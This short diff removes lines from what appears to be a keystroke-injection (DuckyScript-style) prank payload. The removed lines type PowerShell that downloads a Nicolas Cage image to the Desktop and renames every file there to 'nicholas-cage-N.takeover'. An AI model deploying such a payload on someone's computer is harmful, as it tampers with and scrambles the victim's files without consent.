@@ -1,6 +1,0 @@
-STRING Invoke-WebRequest -Uri https://wallpapercave.com/wp/GVO9gKu.jpg -OutFile Desktop\nickcage.jpg
-STRING cd Desktop
-STRING  dir | %{Rename-Item $_ -NewName ("nicholas-cage-{0}.takeover" -f $nr++)}
-STRING Desktop
-STRING nickcage
-STRING b
